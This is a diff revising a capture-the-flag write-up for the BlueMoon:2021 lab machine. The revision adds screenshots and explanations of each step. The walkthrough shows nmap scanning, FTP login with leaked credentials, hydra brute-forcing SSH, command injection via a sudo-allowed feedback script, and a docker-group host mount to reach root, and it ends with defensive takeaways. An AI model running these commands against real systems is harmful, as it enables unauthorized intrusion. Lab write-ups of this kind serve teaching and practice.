@@ -6,66 +6,63 @@
 
 Reference: [BlueMoon: 2021 | ART3M1S](https://art3m1s.gitbook.io/art3m1s/lab-assessment-y/bluemoon-2021)
 
+**Methodology followed:** Reconnaissance → Web Enumeration → Foothold (FTP) → Credential Attack (SSH) → Initial Access → Privilege Escalation → Root.
+
 ---
 
 ## 1. Reconnaissance
 
 ### 1.1 Host Discovery
 
-Used `arp-scan`/passive ARP capture to identify live hosts on the local subnet:
+Before scanning, the local subnet was swept with a passive ARP capture to identify which hosts were live and to pick out the target VM among them. The vendor string `PCS Systemtechnik GmbH` is the Oracle VirtualBox NIC vendor, which is how `192.168.0.202` was identified as the lab target rather than another device on the network.
 
-```
-94 Captured ARP Req/Rep packets, from 11 hosts. Total size: 5640
+![ARP scan identifying live hosts, with the VirtualBox NIC at 192.168.0.202](./screenshots/01-arp-scan.png)
 
-IP              At MAC Address      Count  Len  MAC Vendor / Hostname
-192.168.0.67    bc:5e:91:cf:c0:20   5      300  Honor Device Co., Ltd.
-192.168.0.57    52:f4:70:5d:1e:13   1      60   Unknown vendor
-192.168.0.113   f8:54:f6:1b:9d:b3   11     660  AzureWave Technology Inc.
-192.168.0.112   b2:c0:e9:db:5b:c4   4      240  Unknown vendor
-192.168.0.122   58:c5:87:a5:42:27   1      60   AltoBeam Inc.
-192.168.0.166   b2:be:31:c0:7c:61   6      360  Unknown vendor
-192.168.0.176   2e:00:1d:e6:47:6e   2      120  Unknown vendor
-192.168.0.202   08:00:27:1d:7a:a6   1      60   PCS Systemtechnik GmbH
-192.168.0.181   06:67:7a:12:e9:9c   1      60   Unknown vendor
-192.168.0.186   8c:f8:c5:7f:69:c6   7      420  Intel Corporate
-192.168.0.1     3c:a0:0e:00:1f:c8   55     3300 Unknown vendor
-```
-
-The MAC vendor `PCS Systemtechnik GmbH` (Oracle VirtualBox NIC) on `192.168.0.202` identified the target VM.
+*Figure 1: ARP scan output. The VirtualBox vendor tag on `192.168.0.202` confirms it as the target VM.*
 
 ### 1.2 Port / Service Scan
 
-```bash
+With the target confirmed, an aggressive Nmap scan (`-sC -sV -Pn -vv`) was run to enumerate open ports, running services, and their versions. This step decides which attack surface is available before anything else is attempted.
+
+```
 nmap -sC -sV -Pn -vv -oN bluemoon_nmap.txt 192.168.0.202
 ```
 
-**Key results:**
+![Nmap scan starting against the target](./screenshots/02-nmap-scan-start.png)
 
-```
-PORT   STATE SERVICE REASON         VERSION
-21/tcp open  ftp     syn-ack ttl 64 vsftpd 3.0.3
-22/tcp open  ssh     syn-ack ttl 64 OpenSSH 7.9p1 Debian 10+deb10u2 (protocol 2.0)
-80/tcp open  http    syn-ack ttl 64 Apache httpd 2.4.38 ((Debian))
+*Figure 2: Nmap scan launched against `192.168.0.202`, showing the SYN stealth scan discovering ports 21, 22 and 80.*
 
-MAC Address: 08:00:27:1D:7A:A6 (Oracle VirtualBox virtual NIC)
-Service Info: OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
-```
+![Nmap results showing vsftpd, OpenSSH and the SSH host keys](./screenshots/03-nmap-scan-ports.png)
 
-Three services in scope: **FTP (21)**, **SSH (22)**, **HTTP (80)**.
+*Figure 3: Service/version detection confirms `vsftpd 3.0.3` on FTP and `OpenSSH 7.9p1` on SSH, with host key fingerprints.*
+
+![Nmap results showing the Apache HTTP service and page title](./screenshots/04-nmap-scan-details.png)
+
+*Figure 4: Apache httpd 2.4.38 on port 80, with the page title `BlueMoon:2021`, confirming the web service is in scope.*
+
+![Nmap scan completing](./screenshots/05-nmap-scan-complete.png)
+
+*Figure 5: Scan completes — 1 host up, 3 open ports found.*
+
+**Result:** three services in scope — **FTP (21)**, **SSH (22)**, **HTTP (80)**.
 
 ---
 
 ## 2. Web Enumeration
 
-Browsing to `http://192.168.0.202` returned a maintenance page:
+Browsing to `http://192.168.0.202` returned a generic maintenance page, which gave no useful information on its own, so the next step was to look for hidden content rather than trust the page at face value.
 
-```
-Maintenance!
-Sorry For Delay. We Will Recover Soon.
-Thank You ...
-```
+Further directory/content discovery led to `http://192.168.0.202/hidden_text`:
 
-Further directory/content discovery led to `http://192.168.0.202/hidden_text`, which revealed a **QR code image** with an accompanying note containing a leaked FTP automation script:
+![Maintenance page shown at the web root](./screenshots/06-web-maintenance-page.png)
+
+*Figure 6: The default page at `/hidden_text` as rendered in the browser.*
+
+Inspecting that page revealed a **QR code image** with an accompanying note containing a leaked FTP automation script:
+
+![QR code and note leaking an FTP automation script with credentials](./screenshots/07-leaked-ftp-creds-qr.png)
+
+*Figure 7: The leaked note embeds a bash script that hardcodes FTP credentials — a classic information-disclosure flaw.*
 
 ```bash
 #!/bin/bash
@@ -78,22 +75,24 @@ bye
 EOF
 ```
 
-This exposed a valid FTP credential pair: **`userftp` / `ftpp@ssword`**.
+**Result:** a valid FTP credential pair was exposed — **`userftp` / `ftpp@ssword`**.
 
 ---
 
 ## 3. FTP Access — Foothold Data
 
-Logged in to FTP using the leaked credentials:
+Using the leaked credentials, the FTP service was logged into to see what files the account could reach, since credentials exposed on a public-facing page are often reused for a real foothold.
 
-```bash
+```
 ftp 192.168.0.202
 Name: userftp
 Password: ftpp@ssword
 230 Login successful.
 ```
 
-Listing and downloading available files:
+![FTP login successful and directory listing showing information.txt and p_lists.txt](./screenshots/08-ftp-login-listing.png)
+
+*Figure 8: Logged into FTP as `userftp`; the directory listing shows two retrievable files.*
 
 ```
 ftp> ls -la
@@ -103,45 +102,48 @@ ftp> ls -la
 ftp> mget *
 ```
 
-Two files were retrieved:
+![FTP file transfer completing for both files](./screenshots/09-ftp-download-complete.png)
 
-- **`information.txt`** — likely contained a username hint (e.g. `robin`)
-- **`p_lists.txt`** — a custom password wordlist (363 bytes)
+*Figure 9: Both files downloaded successfully — `information.txt` (147 bytes) and `p_lists.txt` (363 bytes).*
+
+**Result:** two files were retrieved —
+
+- **`information.txt`** — contained a username hint (`robin`)
+- **`p_lists.txt`** — a custom password wordlist (363 bytes), evidently built for this specific target
 
 ---
 
 ## 4. SSH Brute Force
 
-Using the downloaded password list against SSH with `hydra`:
+With a candidate username and a small, targeted wordlist in hand, the next logical step was a credential attack against SSH rather than a generic brute force, since the wordlist was clearly purpose-built for this box.
 
-```bash
+```
 hydra -l robin -P p_lists.txt ssh://192.168.0.202
 ```
 
-**Result:**
+![Hydra successfully cracking the SSH password for robin](./screenshots/10-hydra-bruteforce.png)
 
-```
-[22][ssh] host: 192.168.0.202   login: robin   password: k4rv3ndh4nh4ck3r
-1 of 1 target successfully completed, 1 valid password found
-```
+*Figure 10: Hydra finds a valid password for `robin` on the first attempt, confirming the wordlist was tailored to this account.*
 
-Valid credentials obtained: **`robin` / `k4rv3ndh4nh4ck3r`**
+**Result:** valid credentials obtained — **`robin` / `k4rv3ndh4nh4ck3r`**
 
 ---
 
 ## 5. Initial Shell Access
 
-```bash
+```
 ssh robin@192.168.0.202
 ```
 
-```
-Linux BlueMoon 4.19.0-14-amd64 #1 SMP Debian 4.19.171-2 (2021-01-30) x86_64
-```
+![SSH login as robin succeeding](./screenshots/11-ssh-login.png)
+
+*Figure 11: SSH session established as `robin` on the BlueMoon host.*
 
 ### User Flag
 
-```bash
+Once inside, the user flag was retrieved to confirm the initial foothold before moving on to privilege escalation:
+
+```
 robin@BlueMoon:~$ cat user1.txt
 You Gained User-1 Flag
 
@@ -152,9 +154,9 @@ You Gained User-1 Flag
 
 ## 6. Privilege Escalation — Part 1: `robin` → `jerry`
 
-Checked sudo privileges:
+Checking sudo privileges is a standard next step after gaining a low-privilege shell, since misconfigured sudo rules are one of the most common escalation paths on these boxes.
 
-```bash
+```
 robin@BlueMoon:~$ sudo -l
 ```
 
@@ -163,11 +165,11 @@ User robin may run the following commands on bluemoon:
     (jerry) NOPASSWD: /home/robin/project/feedback.sh
 ```
 
-Inspected the script:
+Inspecting the script showed it reads free-text input and then executes that input directly as a shell command (`$feedback`), with no sanitization. That is a command-injection flaw: whatever is typed as "feedback" is run as-is.
 
-```bash
-robin@BlueMoon:~$ cat project/feedback.sh
-```
+![User flag retrieved, sudo -l output, and feedback.sh script content](./screenshots/12-user-flag-sudo-feedback-script.png)
+
+*Figure 12: The user flag, the sudo rule allowing `feedback.sh` to run as `jerry`, and the vulnerable script itself.*
 
 ```bash
 #!/bin/bash
@@ -181,14 +183,18 @@ $feedback 2>/dev/null
 echo -e "\nThanks For Your FeedBack ... !\n"
 ```
 
-The script **executes user input as a command** (`$feedback`), making it vulnerable to arbitrary command injection. Ran it as `jerry`:
+Exploiting this, the script was run as `jerry` and `/bin/bash` was supplied as the "feedback" value to spawn a shell as that user:
 
-```bash
+```
 sudo -u jerry /home/robin/project/feedback.sh
 ```
 
 - Name: `x`
 - Feedback: `/bin/bash`
+
+![Shell escalated to jerry, who is in the docker group](./screenshots/13-feedback-script-exploit-jerry.png)
+
+*Figure 13: `whoami` and `id` confirm the shell is now running as `jerry`, a member of the `docker` group.*
 
 ```
 whoami
@@ -197,30 +203,36 @@ id
 uid=1002(jerry) gid=1002(jerry) groups=1002(jerry),114(docker)
 ```
 
-Shell escalated to **`jerry`**, who is a member of the **`docker`** group.
+**Result:** shell escalated to **`jerry`**, who is a member of the **`docker`** group — the next privilege-escalation vector.
 
 ---
 
 ## 7. Privilege Escalation — Part 2: `jerry` → `root` (Docker Group Abuse)
 
-Being in the `docker` group without being `root` is a well-known privilege escalation vector, since the Docker daemon runs as root and any container can mount the host filesystem.
+Being in the `docker` group without being `root` is a well-known privilege-escalation vector, because the Docker daemon itself runs as root: any container that user can launch can mount the host filesystem and be used to read or write it as root.
 
-Checked available images:
-
-```bash
+```
 docker images
 ```
+
+![Docker images available to jerry](./screenshots/14-docker-images.png)
+
+*Figure 14: An `alpine` image is already available, which is enough to mount the host filesystem.*
 
 ```
 REPOSITORY  TAG     IMAGE ID       CREATED      SIZE
 alpine      latest  28f6e2705743   5 years ago  5.61MB
 ```
 
-Mounted the host root filesystem into a container and chroot'ed into it:
+The host's root filesystem was mounted into a new container and the container was `chroot`'d into it, which effectively hands over a root shell on the real host, not just inside the container:
 
-```bash
+```
 docker run -v /:/mnt --rm -it alpine chroot /mnt sh
 ```
+
+![whoami and id confirming root after the Docker escape](./screenshots/15-docker-root-escape.png)
+
+*Figure 15: After the chroot, `whoami` returns `root` and `id` shows `uid=0(root)` — full root access on the host.*
 
 ```
 whoami
@@ -229,13 +241,17 @@ id
 uid=0(root) gid=0(root) groups=0(root),1(daemon),2(bin),3(sys),4(adm),6(disk),10(uucp),11,20(dialout),26(tape),27(sudo)
 ```
 
-Full root access on the host achieved.
+**Result:** full root access on the host achieved.
 
 ### Root Flag
 
-```bash
+```
 # cat /root/root.txt
 ```
+
+![Root flag captured](./screenshots/16-root-flag.png)
+
+*Figure 16: Root flag retrieved, confirming root was successfully obtained — `Fl4g{r00t-H4ckTh3P14n3t0nc34g41n}`.*
 
 ```
 ==> Congratulations <==
@@ -254,21 +270,21 @@ Instagram = ___kirthik___
 
 ## 8. Summary
 
-| Stage | Technique | Result |
-|---|---|---|
-| Recon | ARP scan + Nmap | Found FTP, SSH, HTTP |
-| Web | Hidden endpoint (`/hidden_text`) | Leaked FTP credentials via QR/note |
-| FTP | Anonymous-style login with leaked creds | Downloaded username hint + password list |
-| SSH | Hydra brute-force with custom wordlist | Valid creds for `robin` |
-| PrivEsc 1 | Sudo misconfig + command injection in `feedback.sh` | Shell as `jerry` |
-| PrivEsc 2 | Docker group abuse (host filesystem mount) | Full `root` access |
+| Stage     | Technique                                           | Result                                   |
+| --------- | ---------------------------------------------------- | ----------------------------------------- |
+| Recon     | ARP scan + Nmap                                     | Found FTP, SSH, HTTP                     |
+| Web       | Hidden endpoint (`/hidden_text`)                    | Leaked FTP credentials via QR/note        |
+| FTP       | Login with leaked creds                             | Downloaded username hint + password list  |
+| SSH       | Hydra brute-force with custom wordlist              | Valid creds for `robin`                   |
+| PrivEsc 1 | Sudo misconfig + command injection in `feedback.sh` | Shell as `jerry`                          |
+| PrivEsc 2 | Docker group abuse (host filesystem mount)          | Full `root` access                        |
 
 ### Key Takeaways
 
 - **Information disclosure** (hidden web paths, leaked scripts) is often the easiest initial foothold.
-- **Weak/reused credentials** combined with a leaked wordlist make brute-forcing trivial.
+- **Weak/reused credentials** combined with a leaked, purpose-built wordlist make brute-forcing trivial.
 - **Unsanitized user input executed as a shell command** (`$feedback`) is a critical vulnerability — never `eval`/execute raw input.
-- **Docker group membership is effectively root-equivalent** — it should be treated with the same caution as sudo access.
+- **Docker group membership is effectively root-equivalent** and should be treated with the same caution as sudo access.
 
 ---
 
